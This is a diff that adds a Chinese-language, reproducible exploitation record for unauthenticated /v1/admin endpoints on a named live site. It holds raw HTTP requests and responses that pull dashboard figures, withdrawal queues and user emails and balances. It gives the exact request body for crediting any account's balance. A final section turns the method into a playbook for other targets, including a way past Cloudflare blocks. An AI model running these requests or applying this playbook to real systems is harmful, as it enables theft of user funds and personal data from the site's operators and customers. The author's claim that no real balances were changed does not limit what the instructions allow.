@@ -1,0 +1,129 @@
+# vvvgame.io /v1/admin/* 零鉴权管理接口（可复现记录）
+
+## 1. 前置条件
+- 目标：https://vvvgame.io （公网）
+- 凭据：无。不需要 Authorization / Cookie / 账号
+- 实测环境：2026-11-07 15:42–15:52 UTC+8，curl（GitBash），直连
+- 建议：`--noproxy '*'`，避免代理落到不同边缘节点
+
+## 2. 接口清单来源（前端反解）
+站点为 Next.js（turbopack 构建）。取首页 HTML 引用的 `/_next/static/chunks/*.js`，
+grep `/v1/admin`、`admin/`、`adjust-balance` 等关键词，可还原完整管理路由：
+
+```
+/v1/admin/dashboard
+/v1/admin/users?page=&limit=
+/v1/admin/transactions?page=&limit=
+/v1/admin/withdrawals?status=pending|approved|rejected
+/v1/admin/adjust-balance            POST {userId,currency,amount,type:credit|debit,reason}
+/v1/admin/approve-withdrawal/{id}   POST
+/v1/admin/reject-withdrawal/{id}    POST
+```
+
+## 3. 只读侧（取真实经营数据）
+
+### 3.1 后台总览
+```http
+GET /v1/admin/dashboard HTTP/2
+Host: vvvgame.io
+Accept: application/json
+```
+（无 Authorization / Cookie）
+
+回显：
+```http
+HTTP/2 200
+{"totalUsers":13,"activeToday":1,"totalDeposits":1051680.021,"totalWithdrawals":450000,"pendingWithdrawals":1}
+```
+
+### 3.2 否定"IP 白名单/服务端会话"假设（关键对照）
+```http
+GET /v1/admin/dashboard HTTP/2
+Host: vvvgame.io
+Authorization: Bearer invalid.token.here
+```
+回显：HTTP 200，与 3.1 完全相同的 JSON。
+→ 无效 token 不被拒绝，说明不是"信任本机地址"，而是路由整体无鉴权中间件。
+
+### 3.3 待审批提现队列（出金侧全字段）
+```http
+GET /v1/admin/withdrawals?status=pending HTTP/2
+Host: vvvgame.io
+Accept: application/json
+```
+回显（字段语义保留，账号/邮箱已脱敏）：
+```json
+{"withdrawals":[{
+  "id":"b5f955a9-...",
+  "username":"<user-a>",
+  "currency":"USDT",
+  "amount":50000,
+  "status":"pending",
+  "txHash":null,
+  "metadata":{"address":"0x0000000000000000000000000000000000000001","needsApproval":true}
+}]}
+```
+→ 含用户、币种、金额、收款地址、是否需要审批，等于拿到出金审批台。
+
+### 3.4 全量用户 PII + 钱包余额
+```http
+GET /v1/admin/users?page=1&limit=50 HTTP/2
+Host: vvvgame.io
+```
+回显（约 6.2KB，脱敏示例）：
+```json
+{"users":[{"username":"<user-b>","email":"<email>@maildrop.cc",
+  "wallets":[...,{"currency":"USDT","balance":3.01},{"currency":"TRX","balance":5}]}, ...]}
+```
+
+## 4. 写侧（零副作用定性，禁止对真实单据执行）
+
+### 4.1 adjust-balance 进入 DTO 校验层（无 401）
+```http
+POST /v1/admin/adjust-balance HTTP/2
+Host: vvvgame.io
+Content-Type: application/json
+
+{}
+```
+回显：
+```http
+HTTP/2 400
+{"message":["userId must be a string",
+            "currency must be a string",
+            "amount must be a number conforming to the specified constraints",
+            "type must be one of the following values: credit, debit",
+            "reason must be a string"]}
+```
+→ 没有任何鉴权拒绝，请求直接进入业务参数校验；同时精确泄露了 DTO 字段名与枚举值。
+   按该 schema 传 `{"userId":"<uuid>","currency":"USDT","amount":100,"type":"credit","reason":"..."}`
+   即可对任意账号加余额（本次验证**未**对真实用户执行）。
+
+### 4.2 提现审批处理器被执行（500 而非 401）
+```http
+POST /v1/admin/reject-withdrawal/11111111-2222-3333-4444-555555555555 HTTP/2
+Host: vvvgame.io
+Content-Type: application/json
+```
+回显：
+```http
+HTTP/2 500
+{"statusCode":500,"message":"Internal server error"}
+```
+→ 随机 UUID 打空导致未捕获异常，证明控制器/服务层已在无认证情况下执行；
+   换成真实 pending 单号即进入真实拒绝/审批流程。
+
+## 5. 判据小结
+| 观察 | 结论 |
+|---|---|
+| 只读接口 200 + 真实业务字段 | 未授权读成立 |
+| 带无效 Bearer 仍 200 同体 | 排除 IP 白名单/会话信任 |
+| 写接口 400 且报 DTO 字段 | 无鉴权，已进业务层 |
+| 写接口 500（随机 ID） | 处理器已执行，非鉴权拦截 |
+| 401/403 | 该路径已补鉴权或被 WAF 拦 |
+
+## 6. 换目标复用要点
+- 先从前端 bundle 提取 `/v1/admin/*` 全清单，再做只读批量探测（dashboard/users/withdrawals 这类）。
+- 写接口一律用**不存在的 ID / 空 body**定性，绝不实际改余额或推真实出款。
+- 一定要做"无效 token 对照"，否则无法区分"白名单"与"无鉴权"。
+- 若命中 Cloudflare 403，先补浏览器 UA 与同域 Referer 再判。
